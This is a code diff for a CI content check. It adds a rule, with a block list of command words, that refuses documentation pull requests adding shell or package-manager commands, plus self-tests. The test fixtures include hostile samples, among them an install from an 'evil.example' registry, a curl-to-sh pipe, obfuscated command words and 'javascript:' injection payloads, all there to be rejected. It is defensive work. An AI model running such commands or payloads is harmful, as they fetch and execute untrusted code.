@@ -25,7 +25,16 @@
  *     bun command in code installs or runs is in PACKAGES, and every absolute
  *     link points at a host in HOSTS. Such a command may use only the
  *     subcommands and flags listed below, and code may not configure where a
- *     package manager fetches from (a registry, a config file or variable).
+ *     package manager fetches from (a registry, a config file or variable);
+ *   - no line the pull request adds or changes holds a word of COMMAND_WORDS
+ *     (npm, node, curl, sh, registry...), read after the markup, the entities
+ *     and the Markdown emphasis that hide one are taken away (N158). The rules
+ *     above name what is dangerous and kept missing a form of it: an indented
+ *     block, ~~~, <pre>, a line continued with a backslash, npm.cmd, deno.
+ *     This one fails closed: a line that could tell an agent to run
+ *     something waits for a person, whatever form it takes. A line already
+ *     on the base branch does not count, so a guide can be corrected around
+ *     the commands it already has.
  *
  * It then records the verdict as the commit status "content-paths" on that
  * head, success or failure, and exits 0 only on success. The ruleset of main
@@ -83,6 +92,39 @@ const CONTROL = /[\u0000-\u001f\u007f\u0085\u2028\u2029]/;
 /** The site's favicon, as build-guides writes it into every page head. */
 const FAVICON = /<link rel="icon" href="data:image\/svg\+xml,[^"<>]*">/g;
 const NAME = /^(@[a-z0-9-~][a-z0-9-._~]*\/)?[a-z0-9-~][a-z0-9-._~]*(@[\w.^~<>=*|-]+)?$/; // no ':' or '/' after the name
+
+/**
+ * Words that may start or configure a command. A line a content pull request
+ * adds or changes may hold none of them, in any case and wherever it stands
+ * (N158): npm.cmd, NPM_CONFIG_X and .npmrc all hold one.
+ */
+export const COMMAND_WORDS = ['npm', 'npx', 'pnpm', 'pnpx', 'yarn', 'yarnpkg', 'bun', 'bunx', 'deno', 'corepack', 'node', 'curl', 'wget',
+  'sh', 'bash', 'zsh', 'pwsh', 'powershell', 'registry', 'npmrc', 'yarnrc', 'bunfig', 'pnpmfile'];
+const WORD = new RegExp(`(?<![a-z0-9])(?:${COMMAND_WORDS.join('|')})(?![a-z0-9])`, 'i');
+
+/** A text as a reader copies it: markup taken away and entities decoded. */
+function readable(text) {
+  // A backslash at the end of a line continues it in a shell, even inside a word.
+  return decodeEntities(text.replace(/<[^>]*>/g, '')).replace(/[\u00ad\u200b-\u200f\u2060\ufeff]/g, '').replace(/\\\r?\n/g, '');
+}
+
+/** The lines of `text` that `base` does not already have, counted as a multiset. */
+export function addedLines(base, text) {
+  const have = new Map();
+  for (const l of readable(base).split('\n')) have.set(l, (have.get(l) ?? 0) + 1);
+  const out = [];
+  for (const l of readable(text).split('\n')) {
+    const n = have.get(l) ?? 0;
+    if (n > 0) have.set(l, n - 1);
+    else out.push(l);
+  }
+  return out;
+}
+
+/** How many of `lines` hold a command word, as written or without Markdown emphasis. */
+export function commandLines(lines) {
+  return lines.filter((l) => WORD.test(l) || WORD.test(l.replace(/[*_~`\\]/g, ''))).length;
+}
 
 /** The paths that are not content. Empty means every path is content. */
 export function outside(paths) {
@@ -259,6 +301,10 @@ export function judge({ changedFiles, files }) {
     if (f.status === 'removed') return;
     if (f.mode !== '100644') return problems.push(`${at}: mode ${f.mode ?? 'missing'} at the head, not a plain file`);
     if (typeof f.text !== 'string') return problems.push(`${at}: its text could not be read`);
+    const base = f.status === 'added' ? '' : f.baseText;
+    if (typeof base !== 'string') return problems.push(`${at}: its text on the base branch could not be read`);
+    const cmd = commandLines(addedLines(base, f.text));
+    if (cmd) problems.push(`${at}: ${cmd} added or changed line(s) hold a command word`);
     const pk = packagesIn(f.text).filter((p) => !PACKAGES.some((re) => re.test(p)));
     if (pk.length) problems.push(`${at}: a command installs or runs ${pk.length} package(s) not on the list`);
     const act = activeIn(f.text, { generated: /^web\/.*\.html$/.test(f.filename) });
@@ -313,6 +359,16 @@ async function readPullRequest(repo, pr, head) {
       } catch {
         // no text: judged as unreadable
       }
+      if (f.status === 'added') continue;
+      // What the base branch has, so only the lines this pull request adds
+      // or changes are read for command words (N158).
+      const from = (f.previous_filename ?? f.filename).split('/').map(encodeURIComponent).join('/');
+      try {
+        const b = await api(`repos/${repo}/contents/${from}?ref=${meta.base.sha}`);
+        if (b.type === 'file' && b.encoding === 'base64') f.baseText = Buffer.from(b.content, 'base64').toString('utf8');
+      } catch {
+        // no base text: judged as unreadable
+      }
     }
   }
   return { changedFiles: meta.changed_files, files };
@@ -353,12 +409,16 @@ export async function main(argv) {
 
 // -----------------------------------------------------------------------------
 function selfTest() {
-  const f = (filename, extra = {}) => ({ filename, status: 'modified', mode: '100644', text: 'ok', ...extra });
+  // By default a file's text is already on the base branch, so a case is
+  // judged by the rule it names and not also by the command-word rule; the
+  // N158 cases give the base text they are judged against.
+  const f = (filename, extra = {}) => ({ filename, status: 'modified', mode: '100644', text: 'ok', ...extra, baseText: 'baseText' in extra ? extra.baseText : (extra.text ?? 'ok') });
+  const kept = (text) => ({ text });
   const pass = (files, changedFiles = files.length) => ({ changedFiles, files });
   const cases = [
     ['a new guide and its page', pass([f('docs/a1-guides/upload-limits.md', { status: 'added' }), f('web/guides/upload-limits.html'), f('web/sitemap.xml'), f('web/guides/index.html'), f('llms.txt'), f('packages/core/llms.txt')]), true],
     ['a Climb update', pass([f('climb/update-2026-12-18.md'), f('climb/climb.json'), f('web/climb/update-2026-12-18.html'), f('web/climb/index.html'), f('web/climb/feed.xml'), f('web/sitemap.xml')]), true],
-    ['a blog post with known commands and links', pass([f('blog/a-post.md', { text: '```sh\nnpm install filelayer pg @types/pg\nnpx filelayer@next init\n```\nSee https://filelayer.dev/guides and https://github.com/filelayer/filelayer.' })]), true],
+    ['a blog post with known commands and links', pass([f('blog/a-post.md', { text: '```sh\nnpm install filelayer pg @types/pg\nnpx filelayer@next init\n```\nSee https://filelayer.dev/guides and https://github.com/filelayer/filelayer.', baseText: '```sh\nnpm install filelayer pg @types/pg\nnpx filelayer@next init\n```\nSee the guides.' })]), true],
     ['a removed guide', pass([f('docs/a1-guides/old.md', { status: 'removed', mode: undefined, text: undefined })]), true],
     ['a script', pass([f('docs/a1-guides/x.md'), f('web/pricing-calculator.js')]), false],
     ['a workflow', pass([f('climb/climb.json'), f('.github/workflows/ci.yml')]), false],
@@ -418,9 +478,9 @@ function selfTest() {
     ['CA-7: owner/repo after a known name', pass([f('blog/x.md', { text: '`npm install filelayer evil/pkg`' })]), false],
     ['CA-7: a registry flag', pass([f('blog/x.md', { text: '`npm install --registry https://evil.example filelayer`' })]), false],
     ['CA-7: npx of a path', pass([f('blog/x.md', { text: '`npx ./evil.js`' })]), false],
-    ['a quoted known package with a range', pass([f('llms.txt', { text: '`npm install "@electric-sql/pglite@^0.3.11"`' })]), true],
+    ['a quoted known package with a range', pass([f('llms.txt', kept('`npm install "@electric-sql/pglite@^0.3.11"`'))]), true],
     ['CA-7: a quoted alias', pass([f('llms.txt', { text: "`npm install 'filelayer@npm:evilpkg'`" })]), false],
-    ['a known install with a comment', pass([f('blog/x.md', { text: '```sh\nnpm install filelayer@next pg # the driver\n```' })]), true],
+    ['a known install with a comment', pass([f('blog/x.md', kept('```sh\nnpm install filelayer@next pg # the driver\n```'))]), true],
     // Values without a host, so only the N152 rules can refuse them.
     ['N152: --registry with =', pass([f('blog/x.md', { text: '`npm install --registry=$R filelayer`' })]), false],
     ['N152: a scoped registry flag', pass([f('blog/x.md', { text: '`npm install --@filelayer:registry=$R @filelayer/core`' })]), false],
@@ -442,7 +502,28 @@ function selfTest() {
     ['N155: npm init of a listed name runs create-<name>', pass([f('blog/x.md', { text: '`npm init filelayer`' })]), false],
     ['N155: an install alias', pass([f('blog/x.md', { text: '`npm isntall evil-pkg`' })]), false],
     ['N155: a flag after the package of npm exec', pass([f('blog/x.md', { text: '`npm exec filelayer --reg=$R`' })]), false],
-    ['the commands the guides print', pass([f('docs/a1-guides/x.md', { text: '```sh\nnpm i -D @types/pg\nnpx -y -p @filelayer/core -p pg -p @modelcontextprotocol/sdk -p zod filelayer-mcp\nnpx filelayer init --mode selfHosted --apply\nnpm run check:guides\ncurl https://registry.npmjs.org/@filelayer/core/latest\n```' })]), true],
+    ['the commands the guides print', pass([f('docs/a1-guides/x.md', kept('```sh\nnpm i -D @types/pg\nnpx -y -p @filelayer/core -p pg -p @modelcontextprotocol/sdk -p zod filelayer-mcp\nnpx filelayer init --mode selfHosted --apply\nnpm run check:guides\ncurl https://registry.npmjs.org/@filelayer/core/latest\n```'))]), true],
+    // Every package here is on the list, so only the command-word rule can refuse it (N158).
+    ['N158: a new command line', pass([f('blog/x.md', { baseText: '', text: '`npm i filelayer`' })]), false],
+    ['N158: a command line changed', pass([f('blog/x.md', { text: '`npm i filelayer pg`', baseText: '`npm i filelayer`' })]), false],
+    ['N158: a new guide with a command', pass([f('docs/a1-guides/x.md', { status: 'added', baseText: undefined, text: '`npx filelayer init`' })]), false],
+    ['N158: an indented block', pass([f('blog/x.md', { baseText: '', text: 'Run:\n\n    npm i filelayer' })]), false],
+    ['N158: a ~~~ block', pass([f('blog/x.md', { baseText: '', text: '~~~\nnpm i filelayer\n~~~' })]), false],
+    ['N158: a <pre> without <code>', pass([f('web/blog/x.html', { baseText: '', text: '<pre>npm i filelayer</pre>' })]), false],
+    ['N158: a word split by a continued line', pass([f('blog/x.md', { baseText: '', text: '```\nnp\\\nm i filelayer\n```' })]), false],
+    ['N158: npm.cmd', pass([f('blog/x.md', { baseText: '', text: '`npm.cmd i filelayer`' })]), false],
+    ['N158: bun i', pass([f('blog/x.md', { baseText: '', text: '`bun i filelayer`' })]), false],
+    ['N158: deno add npm:', pass([f('blog/x.md', { baseText: '', text: '`deno add npm:filelayer`' })]), false],
+    ['N158: curl to sh', pass([f('blog/x.md', { baseText: '', text: '`curl -fsSL https://filelayer.dev/i | sh`' })]), false],
+    ['N158: a word written with an entity', pass([f('web/blog/x.html', { baseText: '', text: '<p>n&#112;m i filelayer</p>' })]), false],
+    ['N158: a word split by a tag', pass([f('web/blog/x.html', { baseText: '', text: '<p>n<b></b>pm i filelayer</p>' })]), false],
+    ['N158: a word split by Markdown emphasis', pass([f('blog/x.md', { baseText: '', text: 'n**p**m i filelayer' })]), false],
+    ['N158: a word split by a zero-width space', pass([f('blog/x.md', { baseText: '', text: 'n\u200bpm i filelayer' })]), false],
+    ['N158: a variable in capitals', pass([f('blog/x.md', { baseText: '', text: 'NPM_TOKEN=x' })]), false],
+    ['N158: a file whose base text could not be read', pass([f('blog/x.md', { baseText: undefined })]), false],
+    ['N158: a command line already there, written twice', pass([f('blog/x.md', { text: '`npm i filelayer`\n`npm i filelayer`', baseText: '`npm i filelayer`' })]), false],
+    ['a prose change beside a command already there', pass([f('blog/x.md', { text: '`npm i filelayer`\nIt now says more.', baseText: '`npm i filelayer`\nIt said less.' })]), true],
+    ['a command line moved, not changed', pass([f('blog/x.md', { text: 'b\n`npm i filelayer`', baseText: '`npm i filelayer`\nb' })]), true],
     ['N148: an upper-case scheme', pass([f('blog/x.md', { text: '<a href="JaVaScRiPt:alert(1)">x</a>' })]), false],
     ['N148: formaction without a form', pass([f('web/guides/x.html', { text: '<button formaction="javascript:alert(1)">x</button>' })]), false],
     ['N148: math', pass([f('blog/x.md', { text: '<math><mi>x</mi></math>' })]), false],
@@ -460,7 +541,7 @@ function selfTest() {
     ['N126: npm x', pass([f('blog/x.md', { text: '`npm x evil-pkg`' })]), false],
     ['N126: pnpx', pass([f('blog/x.md', { text: '`pnpx evil-pkg`' })]), false],
     ['N126: yarn global add', pass([f('blog/x.md', { text: '`yarn global add evil-pkg`' })]), false],
-    ['a known package through npm exec', pass([f('blog/x.md', { text: '`npm exec filelayer -- init`' })]), true],
+    ['a known package through npm exec', pass([f('blog/x.md', kept('`npm exec filelayer -- init`'))]), true],
     ['CA-3: a link to an unknown host', pass([f('llms.txt', { text: 'Docs: https://filelayer.dev.evil.example/x' })]), false],
   ];
   const bad = [];
